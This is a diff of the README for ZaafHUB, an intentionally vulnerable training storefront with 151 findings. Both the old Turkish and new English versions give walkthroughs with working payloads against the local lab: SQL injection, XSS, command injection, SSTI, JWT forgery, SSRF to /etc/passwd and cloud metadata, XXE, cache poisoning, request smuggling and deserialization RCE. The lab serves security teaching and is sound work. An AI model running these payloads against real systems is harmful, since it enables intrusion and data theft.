@@ -1,47 +1,85 @@
-# ZaafHUB — 151 zafiyetli web + mobil laboratuvarı
+# ZaafHUB — a vulnerable storefront with 151 findings
 
-ZaafHUB, Northstar Supply adlı küçük bir mağazanın vitrini gibi görünen; arka planda ise Juice Shop tarzı puanlı, ipuçlu ve otomatik doğrulanan bir güvenlik eğitim laboratuvarı. Amaç tek bir "flag" bulmak değil; SQL enjeksiyonundan request smuggling'e, IDOR'dan mobil WebView XSS'ine kadar **14 kategoride 151 zafiyeti** gerçek endpoint'ler üzerinde sömürmek.
+ZaafHUB is a fictional e-commerce store called **Northstar Supply**. To a shopper it looks like a small, carefully made home-goods shop: a hero, categories, product pages, a bag, checkout, order history and an account area. To a security researcher it is a deliberately broken application with **151 findings across 14 categories**.
 
-![ZaafHUB dashboard](writeup/01-dashboard.png)
+There is no playground and no map. The storefront is the map. The only place that admits this is the **research desk** under the account area, where findings, flags, points and the leaderboard live.
 
-> Bu laboratuvar bilinçli olarak güvensizdir. Yalnızca yerel makinede veya izole bir ağda çalıştırın. Üretim ortamına taşımayın.
+![Northstar Supply home page](writeup/01-home.png)
 
-## İçindekiler
+> Everything here is intentionally insecure. Run it on localhost or an isolated network. Do not expose it to the public internet.
 
-- [Ne var?](#ne-var)
-- [Mimari](#mimari)
-- [Çalıştırma](#çalıştırma)
-- [Puanlama ve flag sistemi](#puanlama-ve-flag-sistemi)
-- [Kategori dağılımı](#kategori-dağılımı)
-- [Adım adım çözümler](#adım-adım-çözümler)
-- [Mobil taraf](#mobil-taraf)
-- [Doğrulama ve testler](#doğrulama-ve-testler)
-- [Tam liste](#tam-liste)
+## Contents
 
-## Ne var?
+- [What a visitor sees](#what-a-visitor-sees)
+- [Where the findings are](#where-the-findings-are)
+- [Architecture](#architecture)
+- [Running the lab](#running-the-lab)
+- [Scoring and flags](#scoring-and-flags)
+- [Category breakdown](#category-breakdown)
+- [Walkthroughs](#walkthroughs)
+- [Mobile app](#mobile-app)
+- [Verification](#verification)
+- [Solution guide](#solution-guide)
+- [Design notes](#design-notes)
 
-- **Web konsolu:** Dashboard, challenge board, canlı skor tablosu, API playground, mağaza ve DOM XSS arama sayfası.
-- **Mobil istemci:** Expo tabanlı iOS/Android uygulaması. Aynı API'yi kullanır; hardcoded secret, insecure storage, exported activity, BOLA ve WebView XSS gibi mobil odaklı görevleri vardır.
-- **151 challenge:** 39 Easy, 46 Medium, 48 Hard, 18 Expert. Toplam **4.880 puan**.
-- **Otomatik doğrulama:** Çoğu challenge, zafiyet tetiklendiği anda çözülür. Alternatif olarak `ZAF{CHALLENGE-ID}` formatındaki flag gönderilebilir.
-- **Gerçek veri:** Ürünler, siparişler, kullanıcılar, yorumlar, faturalar ve loglar API üzerinden sunulur.
-- **Tekrar üretilebilir test:** `npm test` içindeki test, 151 challenge'ın tamamını gerçek HTTP istekleriyle sömürür ve skoru doğrular.
+## What a visitor sees
 
-![Challenge board](writeup/02-challenges.png)
+The main navigation is a normal store: **Shop all**, **Carry**, **Desk**, **Audio**, **Our story**, search, account and bag. There is no “challenge”, “XSS” or “SQL injection” item anywhere.
 
-## Mimari
+![Shop collection](writeup/02-shop.png)
 
-| Parça                           | Teknoloji                           | Görev                                                                 |
-| ------------------------------- | ----------------------------------- | --------------------------------------------------------------------- |
-| `apps/api`                      | Node.js + Express 5 + `node:sqlite` | Zafiyetli endpoint'ler, challenge motoru, puanlama, static sızıntılar |
-| `apps/web`                      | React 19 + Vite                     | Dashboard, challenge board, playground, mağaza, DOM XSS               |
-| `apps/mobile`                   | Expo / React Native                 | Mobil laboratuvar istemcisi                                           |
-| `packages/shared`               | TypeScript                          | Ortak model tanımları                                                 |
-| `scripts/verify-challenges.mjs` | Node                                | 151 challenge için uçtan uca exploit koşucusu                         |
+Product pages include descriptions, stock, quantity, reviews, materials, shipping information and a real review form. Reviews are published instantly — and rendered as HTML.
 
-Motorda her challenge şu alanlarla tanımlı: `id`, `title`, `category`, `difficulty`, `points`, `description`, `hint`, `flag`. Oyuncu kimliği `x-player` header'ı veya `zh_player` cookie'siyle taşınır; ilerleme `.data/lab-progress.json` içinde saklanır.
+![Commuter Pack product page](writeup/03-product.png)
 
-## Çalıştırma
+The bag, checkout and order confirmation are fully clickable. Checkout is a demo: no card data is collected, but the order flow and totals behave like a real store.
+
+![Bag](writeup/04-cart.png)
+
+![Checkout](writeup/05-checkout.png)
+
+Search looks like a normal product search. The result summary is inserted with `innerHTML`, which is one of the places worth investigating.
+
+![Search results](writeup/06-search.png)
+
+The account area holds saved addresses, order history and the research programme entry point.
+
+![Account area](writeup/07-account.png)
+
+## Where the findings are
+
+The research desk is linked from the account page and the footer (“Security research”). It shows:
+
+- current points and completion,
+- every finding grouped by category and difficulty,
+- a flag input for each finding,
+- the leaderboard and a short explanation of the programme.
+
+It intentionally publishes **no hints and no endpoints**. A researcher has to explore the storefront, read the API traffic, tamper with requests and find the bug before the flag means anything.
+
+![Research desk](writeup/08-research-desk.png)
+
+Flags use the form `ZAF{FINDING-ID}`. Many findings also solve automatically when the vulnerable behaviour is triggered, so a correct exploit immediately updates the points.
+
+![Accepted finding](writeup/09-finding-accepted.png)
+
+## Architecture
+
+| Part                            | Technology                        | Purpose                                             |
+| ------------------------------- | --------------------------------- | --------------------------------------------------- |
+| `apps/api`                      | Node.js, Express 5, `node:sqlite` | Storefront API, vulnerable handlers, scoring engine |
+| `apps/web`                      | React 19, Vite, React Router      | Storefront, checkout, account and research desk     |
+| `apps/mobile`                   | Expo / React Native               | Real shopping app with a hidden research section    |
+| `packages/shared`               | TypeScript                        | Shared model types                                  |
+| `scripts/verify-challenges.mjs` | Node                              | End-to-end exploit runner for all 151 findings      |
+
+The API is mounted twice: the friendly storefront paths (`/api/products`, `/api/auth/login`, `/api/orders/:id`) and the lab paths (`/api/lab/...`) hit the same handlers. The UI uses the friendly paths.
+
+Player identity comes from the `x-player` header or the `zh_player` cookie. Progress is stored in `.data/lab-progress.json`.
+
+## Running the lab
+
+Requires Node.js 24 or later.
 
 ```sh
 npm ci
@@ -49,225 +87,187 @@ npm run build
 npm start
 ```
 
-Açılan adres: <http://127.0.0.1:8790>. Geliştirme için:
+Open <http://127.0.0.1:8790>. For development:
 
 ```sh
-npm run dev        # API :8790 + Vite :5175
+npm run dev    # API :8790 + Vite :5175
 ```
 
-Mobil istemci:
+Mobile:
 
 ```sh
 npm run mobile:ios
-# veya
+# or
 npm run mobile:android
 ```
 
-Web konsolunda **Mobile → Generate pairing code** ile kod alın, Expo uygulamasına girin.
+## Scoring and flags
 
-## Puanlama ve flag sistemi
-
-- Her challenge'ın flag'i `ZAF{CHALLENGE-ID}` biçimindedir. Örneğin: `ZAF{DEFAULT-CREDENTIALS}`.
-- Challenge board'daki karta flag girip **Submit** diyebilirsiniz.
-- Daha eğlencelisi: zafiyeti doğrudan tetikleyin. Endpoint, sömürüyü fark ettiğinde challenge'ı otomatik çözer ve yanıta `X-Challenge-Solved` header'ı ekler.
-- API ile oynamak için aynı oyuncu kimliğini kullanın:
+- Each finding has a difficulty: Easy 10, Medium 25, Hard 50, Expert 100 points.
+- Flags are `ZAF{FINDING-ID}`, for example `ZAF{DEFAULT-CREDENTIALS}`.
+- Submit a flag at the research desk or with:
 
 ```sh
-curl -H 'x-player: hunter' http://127.0.0.1:8790/api/lab/progress
-curl -H 'x-player: hunter' http://127.0.0.1:8790/api/lab/catalog
+curl -X POST http://127.0.0.1:8790/api/challenges/sqli-login-bypass/flag \
+  -H 'content-type: application/json' \
+  -H 'x-player: hunter' \
+  -d '{"flag":"ZAF{SQLI-LOGIN-BYPASS}"}'
 ```
 
-![Çözülen challenge](writeup/03-challenge-solved.png)
+- Most handlers call the scoring engine when the exploit fires, so you do not always need the flag text.
+- The score board is public; progress is per player id.
 
-## Kategori dağılımı
+## Category breakdown
 
-| Kategori                   | Adet | Örnek zafiyetler                                                        |
-| -------------------------- | ---: | ----------------------------------------------------------------------- |
-| SQL & NoSQL Injection      |   13 | login bypass, UNION, blind, time-based, stacked, NoSQL `$ne`, LDAP      |
-| Cross-Site Scripting       |   13 | reflected, stored, DOM, SVG, JSONP, CSP bypass, cookie theft            |
-| Command Injection & SSTI   |    9 | ping, DNS, backup, blind callback, `{{7*7}}`, process.env               |
-| Authentication & Session   |   17 | default creds, JWT none/weak/kid, reset token, 2FA, OAuth state         |
-| Access Control (IDOR/BOLA) |   11 | order/invoice/profile IDOR, mobile BOLA, mass assignment, tenant header |
-| Business Logic             |   11 | price tampering, negative quantity, coupon stacking, race, refund abuse |
-| Files & Paths              |   11 | path traversal, LFI/RFI, zip slip, upload, .git, backup, source map     |
-| SSRF & Network             |    9 | localhost, file://, metadata, gopher, redirect, blind SSRF, XXE         |
-| API & GraphQL              |   11 | introspection, GraphQL IDOR/injection, batching, API version bypass     |
-| Cache & HTTP               |   12 | cache poisoning/deception, CL.TE, TE.CL, desync, open redirect, CORS    |
-| Cryptography               |    7 | MD5, ECB, predictable OTP/PRNG, base64, hardcoded key, XOR              |
-| Deserialization            |    6 | prototype pollution, node-serialize, YAML, PHP, Java, JSON proto        |
-| Mobile                     |    9 | hardcoded secret, storage, logs, backup, exported activity, WebView     |
-| Information Disclosure     |   12 | .env, robots, .git, logs, stack trace, actuator, package.json           |
+| Category                   | Findings | Max points |
+| -------------------------- | -------: | ---------: |
+| SQL & NoSQL Injection      |       13 |        480 |
+| Cross-Site Scripting       |       13 |        545 |
+| Command Injection & SSTI   |        9 |        320 |
+| Authentication & Session   |       17 |        420 |
+| Access Control (IDOR/BOLA) |       11 |        355 |
+| Business Logic             |       11 |        365 |
+| Files & Paths              |       11 |        290 |
+| SSRF & Network             |        9 |        385 |
+| API & GraphQL              |       11 |        265 |
+| Cache & HTTP               |       12 |        475 |
+| Cryptography               |        7 |        220 |
+| Deserialization            |        6 |        350 |
+| Mobile                     |        9 |        245 |
+| Information Disclosure     |       12 |        165 |
 
-Tam liste ve ipuçları: [`docs/CHALLENGES.md`](CHALLENGES.md).
+The complete catalogue with titles, difficulty and points is in [`CHALLENGES.md`](CHALLENGES.md).
 
-## Adım adım çözümler
+## Walkthroughs
 
-Aşağıdaki örnekler gerçek uygulamaya karşı çalışır. Her biri `npm test` sırasında da otomatik doğrulanır.
+The full answer key for every finding is in [`SOLUTIONS.md`](SOLUTIONS.md). The sections below show representative attacks and how they fit into the storefront narrative.
 
-### 1. SQL injection ile admin girişi
+### 1. SQL injection in the sign-in form
 
-Login endpoint'i sorguyu string birleştirmeyle kurar:
+The login handler builds the query with string concatenation:
 
 ```http
-POST /api/lab/auth/login
+POST /api/auth/login
 Content-Type: application/json
 
 {"username":"' OR 1=1--","password":"x"}
 ```
 
-Yanıt, `role: "admin"` olan kullanıcıyı döner. `sqli-login-bypass` otomatik çözülür.
-
-Katalog aramasında ise `UNION` ile gizli satır çekilir:
+The response returns the administrator account. The same weakness appears in catalogue search (`UNION`), lookup (`blind` and `time-based`), sorting (`ORDER BY`) and a second-order profile query.
 
 ```sh
-curl 'http://127.0.0.1:8790/api/lab/products?search=%27%20UNION%20SELECT%201--'
+curl 'http://127.0.0.1:8790/api/products?search=%27%20UNION%20SELECT%201--'
 ```
 
-Yanıtta `ZH-SQLI-UNION` adlı sahte ürün ve flag görünür.
+Expected: a synthetic `ZH-SQLI-UNION` row and the finding `sqli-union-search`.
 
-### 2. Reflected, stored ve DOM XSS
+### 2. Cross-site scripting in reviews and search
 
-```sh
-# Reflected
-curl 'http://127.0.0.1:8790/api/lab/xss/reflect?name=%3Cscript%3Ealert(1)%3C/script%3E'
-
-# Stored review
-curl -X POST http://127.0.0.1:8790/api/lab/xss/reviews \
-  -H 'content-type: application/json' \
-  -d '{"body":"<img src=x onerror=alert(1)>","format":"html"}'
-```
-
-Web arayüzünde **Search** sayfası, `q` parametresini `innerHTML` içine yazar. Şu payload DOM XSS'i tetikler:
+The product page renders review bodies as HTML. Publish this as a review:
 
 ```html
-<img src="x" onerror="alert(document.domain)" />
+<img src="x" onerror="alert(1)" />
 ```
 
-![DOM XSS](writeup/06-dom-xss.png)
+The review executes immediately for every visitor. The storefront search page has a DOM XSS sink in its result header, and the API also contains reflected, attribute, SVG, JSONP, header and CSP variants.
 
-Sayfadaki **Send DOM-XSS beacon** butonu, script çalıştığında gönderilen beacon'ı simüle eder ve görevi çözer.
+### 3. Command injection in the shipping tools
 
-### 3. Command injection
-
-Ping aracı host'u doğrudan shell'e verir:
+Small operational endpoints power the demo store:
 
 ```sh
-curl 'http://127.0.0.1:8790/api/lab/ping?host=127.0.0.1%3B%20id'
+curl 'http://127.0.0.1:8790/api/ping?host=127.0.0.1%3B%20id'
 ```
 
-Çıktıda `uid=...` görünür. Playground'daki **Ping tool** kartı bunu görselleştirir.
+`uid=...` in the output confirms shell execution. DNS lookup and backup naming use the same pattern. A blind variant hides output and expects a callback to `/api/hit/cmdi`.
 
-![Command injection](writeup/04-playground-cmdi.png)
+### 4. Server-side template injection
 
-Blind varyantta çıktı yoktur; callback kullanın:
+The order-greeting template evaluates expressions:
 
 ```sh
-curl 'http://127.0.0.1:8790/api/lab/ping/blind?host=127.0.0.1%3B%20curl%20http://127.0.0.1:8790/api/lab/hit/cmdi'
+curl 'http://127.0.0.1:8790/api/ssti?name=%7B%7B7*7%7D%7D'
+# Hello 49!
 ```
 
-### 4. SSTI
+Escalate to the environment:
 
 ```sh
-curl 'http://127.0.0.1:8790/api/lab/ssti?name=%7B%7B7*7%7D%7D'
+curl 'http://127.0.0.1:8790/api/ssti/rce?name=process.env.ZH_SSTI_FLAG'
 ```
 
-`Hello 49!` döner. Daha ileri seviye:
+### 5. IDOR and BOLA
+
+Order, invoice and profile ids are sequential and ownership is never checked:
 
 ```sh
-curl 'http://127.0.0.1:8790/api/lab/ssti/rce?name=process.env.ZH_SSTI_FLAG'
+curl http://127.0.0.1:8790/api/orders/1002
+curl http://127.0.0.1:8790/api/invoices/1002
+curl http://127.0.0.1:8790/api/users/3
+curl http://127.0.0.1:8790/api/mobile/orders/1003
 ```
 
-### 5. IDOR / BOLA
+The UI is signed in as `demo`, so changing the id in the URL or a request is enough.
 
-Sipariş, fatura ve profil kimlikleri sıralıdır ve sahiplik kontrolü yoktur:
+### 6. JWT abuse
+
+The JWT verifier accepts three classic mistakes: `alg=none`, the secret `zaafhub`, and `kid` path traversal. A forged admin token is accepted by:
 
 ```sh
-curl http://127.0.0.1:8790/api/lab/orders/1002      # alice'in siparişi
-curl http://127.0.0.1:8790/api/lab/invoices/1002    # alice'in faturası
-curl http://127.0.0.1:8790/api/lab/users/3          # alice'in profili
-curl http://127.0.0.1:8790/api/lab/mobile/orders/1003
+curl 'http://127.0.0.1:8790/api/jwt/profile?token=<forged>'
 ```
 
-Mobil API'de aynı hata `mobile-bola` olarak ayrı puanlanır.
+Three separate findings cover the three bugs.
 
-### 6. JWT saldırıları
-
-`/api/lab/jwt/profile` üç ayrı hatayı kabul eder:
-
-```js
-// alg=none
-header = { alg: 'none', typ: 'JWT' };
-payload = { sub: 1, role: 'admin' };
-token = base64url(header) + '.' + base64url(payload) + '.';
-```
-
-```js
-// zayıf secret: zaafhub
-// kid path traversal: kid=/dev/null, boş secret ile imzala
-```
-
-Üçü de ayrı challenge: `jwt-none`, `jwt-weak-secret`, `jwt-kid-traversal`.
-
-### 7. SSRF ve XXE
+### 7. SSRF and XXE
 
 ```sh
-curl 'http://127.0.0.1:8790/api/lab/fetch?url=file:///etc/passwd'
-curl 'http://127.0.0.1:8790/api/lab/fetch?url=http://169.254.169.254/latest/meta-data/'
-curl 'http://127.0.0.1:8790/api/lab/fetch?url=gopher://127.0.0.1:6379/_INFO'
+curl 'http://127.0.0.1:8790/api/fetch?url=file:///etc/passwd'
+curl 'http://127.0.0.1:8790/api/fetch?url=http://169.254.169.254/latest/meta-data/'
+curl 'http://127.0.0.1:8790/api/fetch?url=gopher://127.0.0.1:6379/_INFO'
 ```
 
-XXE:
-
-```xml
-<!DOCTYPE x [<!ENTITY f SYSTEM "file:///etc/passwd">]>
-<x>&f;</x>
-```
+The XML importer expands external entities:
 
 ```sh
-curl -X POST http://127.0.0.1:8790/api/lab/xml \
+curl -X POST http://127.0.0.1:8790/api/xml \
   -H 'content-type: application/xml' \
   --data-binary '<!DOCTYPE x [<!ENTITY f SYSTEM "file:///etc/passwd">]><x>&f;</x>'
 ```
 
-### 8. İş mantığı: fiyat, negatif adet ve race condition
+### 8. Business logic: prices, coupons and race conditions
+
+The checkout trusts the client total, the cart trusts the client price, and gift-card updates are not atomic:
 
 ```sh
-curl -X POST http://127.0.0.1:8790/api/lab/shop/cart \
+curl -X POST http://127.0.0.1:8790/api/shop/cart \
   -H 'content-type: application/json' \
   -d '{"id":2,"price":1}'
 
-curl -X POST http://127.0.0.1:8790/api/lab/shop/checkout \
+curl -X POST http://127.0.0.1:8790/api/shop/checkout \
   -H 'content-type: application/json' \
   -d '{"total":1,"currency":"JPY"}'
-```
 
-Hediye kartı bakiyesi atomik güncellenmez. İki eşzamanlı istek bakiyeyi iki kez düşürür:
-
-```sh
-curl -X POST http://127.0.0.1:8790/api/lab/shop/gift-card -H 'content-type: application/json' -d '{"code":"GIFT-1001"}' &
-curl -X POST http://127.0.0.1:8790/api/lab/shop/gift-card -H 'content-type: application/json' -d '{"code":"GIFT-1001"}' &
+curl -X POST http://127.0.0.1:8790/api/shop/gift-card \
+  -H 'content-type: application/json' -d '{"code":"GIFT-1001"}' &
+curl -X POST http://127.0.0.1:8790/api/shop/gift-card \
+  -H 'content-type: application/json' -d '{"code":"GIFT-1001"}' &
 wait
 ```
 
-### 9. Cache poisoning, deception ve request smuggling
+### 9. Cache poisoning, deception and smuggling
 
-Cache anahtarı `X-Forwarded-Host`'u yok sayar:
-
-```sh
-curl -H 'X-Forwarded-Host: evil.example' http://127.0.0.1:8790/api/lab/cache/page
-curl http://127.0.0.1:8790/api/lab/cache/page        # zehirli yanıt
-```
-
-Cache deception, `account.css` yolunun kullanıcı verisiyle önbelleğe alınmasıdır:
+The shared cache ignores `X-Forwarded-Host`:
 
 ```sh
-curl http://127.0.0.1:8790/api/lab/cache/account.css
+curl -H 'X-Forwarded-Host: evil.example' http://127.0.0.1:8790/api/cache/page
+curl http://127.0.0.1:8790/api/cache/page
 ```
 
-Smuggling laboratuvarı proxy'nin CL/TE kararlarını modeller. Endpoint hem `Content-Length` hem `Transfer-Encoding` gördüğünde ve `X-Smuggled` işareti taşıdığında CL.TE / TE.CL görevini çözer:
+`account.css` stores private account data as a cacheable CSS file. The smuggling lab models a front-end/back-end parser disagreement and uses `X-Smuggled` to mark the winning parser:
 
 ```http
-POST /api/lab/smuggle HTTP/1.1
+POST /api/smuggle HTTP/1.1
 Host: 127.0.0.1:8790
 Content-Length: 2
 Transfer-Encoding: chunked
@@ -279,123 +279,80 @@ X-Smuggled: 1
 ### 10. Deserialization
 
 ```sh
-# Prototype pollution
-curl -X POST http://127.0.0.1:8790/api/lab/deserialize/merge \
+curl -X POST http://127.0.0.1:8790/api/deserialize/merge \
   -H 'content-type: application/json' \
   -d '{"__proto__":{"polluted":"yes"}}'
 
-# node-serialize tarzı fonksiyon çağrısı
-curl -X POST http://127.0.0.1:8790/api/lab/deserialize/node \
+curl -X POST http://127.0.0.1:8790/api/deserialize/node \
   -H 'content-type: application/json' \
   -d '{"rce":"_$$ND_FUNC$$_function(){return 7*7}()"}'
 ```
 
-PHP ve Java payload'ları base64 olarak gönderilir; `O:` ve `rO0AB` sihirli baytları yeterlidir.
+PHP, Java, YAML and JSON prototype variants are also present.
 
-### 11. Bilgi sızıntısı
+### 11. Information disclosure
 
 ```sh
 curl http://127.0.0.1:8790/.env
-curl http://127.0.0.1:8790/robots.txt
 curl http://127.0.0.1:8790/.git/HEAD
 curl http://127.0.0.1:8790/backup.zip
 curl http://127.0.0.1:8790/logs/app.log
-curl http://127.0.0.1:8790/api/lab/debug
-curl http://127.0.0.1:8790/api/lab/actuator/env
+curl http://127.0.0.1:8790/api/debug
+curl http://127.0.0.1:8790/api/actuator/env
 ```
 
-`/api/lab/boom` bilinçli olarak stack trace döndürür.
+`/api/boom` returns a full stack trace by design.
 
-### 12. Mobil
+## Mobile app
 
-Mobil uygulama aynı API'yi kullanır; ancak kendine ait hataları vardır:
+The Expo client is a real shop: home, catalogue, product detail, bag, checkout and account. It uses the same API. The account screen contains the research entry point and the mobile-category findings.
 
-```sh
-curl http://127.0.0.1:8790/api/lab/mobile/config       # hardcoded API key
-curl http://127.0.0.1:8790/api/lab/mobile/storage      # token in SharedPreferences
-curl http://127.0.0.1:8790/api/lab/mobile/logs         # verbose OkHttp log
-curl http://127.0.0.1:8790/api/lab/mobile/backup       # adb backup içeriği
-curl http://127.0.0.1:8790/api/lab/mobile/exported     # exported DebugActivity
-curl http://127.0.0.1:8790/api/lab/mobile/invoices/1003
-```
+![Mobile home](writeup/10-mobile-home.png)
 
-WebView, gelen HTML'i `unsafe-inline` CSP ile yükler:
+![Mobile shop](writeup/11-mobile-shop.png)
 
-```sh
-curl 'http://127.0.0.1:8790/api/lab/mobile/webview?html=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E'
-```
+![Mobile research](writeup/12-mobile-research.png)
 
-![Mobil dashboard](writeup/08-mobile-dashboard.png)
+The mobile attack surface includes a hardcoded API key, insecure local storage, verbose logs, an exported debug activity, backup leakage, certificate-pinning bypass, BOLA and WebView XSS.
 
-![Mobil challenge listesi](writeup/09-mobile-challenges.png)
-
-![Mobil laboratuvar sayfası](writeup/10-mobile-labs.png)
-
-## Doğrulama ve testler
-
-### Challenge doğrulama
+## Verification
 
 ```sh
 npm test
 ```
 
-Bu komut şunları çalıştırır:
-
-1. Mobil eşleştirme ve oturum testleri.
-2. Sağlayıcı yönlendirme testleri.
-3. **151 challenge doğrulama testi:** `scripts/verify-challenges.mjs` her challenge için gerçek HTTP isteği atar ve skorun `151/151` olduğunu doğrular.
-
-Örnek çıktı:
+This runs unit tests, provider routing tests, pairing tests and the full 151-finding exploit suite. The expected ending is:
 
 ```text
 Solved 151/151 (151 checks)
-Player: test-suite
 ```
 
-Tek başına çalıştırmak için:
-
-```sh
-npm run build -w @zaafhub/api
-ZAAFHUB_PORT=8790 npm start &          # ayrı terminalde
-ZH_BASE=http://127.0.0.1:8790 node scripts/verify-challenges.mjs
-```
-
-### Tarayıcı testleri
+Browser tests:
 
 ```sh
 npx playwright install chromium
 npm run test:e2e
 ```
 
-Kapsam: dashboard, challenge board, flag gönderimi, DOM XSS beacon, mağaza yorumu ve mobil görünüm.
+They cover the storefront home page, product-to-checkout flow, search rendering, research-desk flag submission, and the mobile viewport.
 
-### Ekran görüntülerini yenileme
+Regenerate documentation:
 
 ```sh
-npm run build
-node scripts/capture-writeup.mjs        # docs/writeup/*.png
-node scripts/generate-challenge-doc.mjs # docs/CHALLENGES.md
+npm run docs:writeup      # screenshots
+npm run docs:challenges   # docs/CHALLENGES.md
+npm run docs:solutions    # docs/SOLUTIONS.md
 ```
 
-## Tam liste
+## Solution guide
 
-151 görevin tamamı, zorluk seviyeleri ve ipuçları [`docs/CHALLENGES.md`](CHALLENGES.md) dosyasında. Bazı öne çıkanlar:
+[`SOLUTIONS.md`](SOLUTIONS.md) contains a reproduction note for every finding, grouped by category. It is the answer key — read it after trying the storefront.
 
-- `sqli-union-search`, `sqli-time-based`
-- `xss-dom`, `xss-mxss`, `xss-cookie-theft`
-- `jwt-kid-traversal`, `predictable-reset-token`
-- `race-condition`, `coupon-stacking`
-- `zip-slip`, `log-poisoning`
-- `ssrf-gopher`, `xxe-ssrf`
-- `cache-poisoning`, `cache-deception`, `request-smuggling-clte`, `request-smuggling-tecl`
-- `prototype-pollution`, `yaml-deserialization`
-- `mobile-pinning-bypass`, `mobile-webview-xss`
+## Design notes
 
-## Notlar ve sınırlar
+- The storefront deliberately contains no “lab” navigation. The only challenge UI is the research desk, reached through the account/footer.
+- Upload endpoints accept JSON (`name`, `content`) rather than multipart so every exploit is reproducible with curl.
+- Request smuggling is modelled in one process with a real CL/TE header conflict and an `X-Smuggled` marker; it teaches the parser disagreement without requiring a second proxy.
+- All data is fictional and stored locally. No payment is collected.
 
-- Request smuggling ve bazı proxy davranışları, tek süreçli laboratuvarı sadeleştirmek için header tabanlı simüle edilir; yine de gerçek CL/TE çelişkisini ve `X-Smuggled` işaretini kullanır.
-- Dosya yükleme endpoint'i multipart yerine JSON (`name`, `content`) kabul eder; bu, tarayıcıdan ve testlerden tekrarlanabilir exploit yazmayı kolaylaştırır.
-- Bazı zafiyetler kasıtlı olarak "gerçekçi ama küçük" tutulmuştur. Amaç her birini ayrı bir üretim kodu gibi değil, öğrenilebilir bir oracle olarak sunmaktır.
-- Laboratuvarı internete açmayın: `/.env`, `/.git`, loglar ve zayıf sırlar herkese açıktır.
-
-İyi avlar. 🕵️
+Happy hunting.
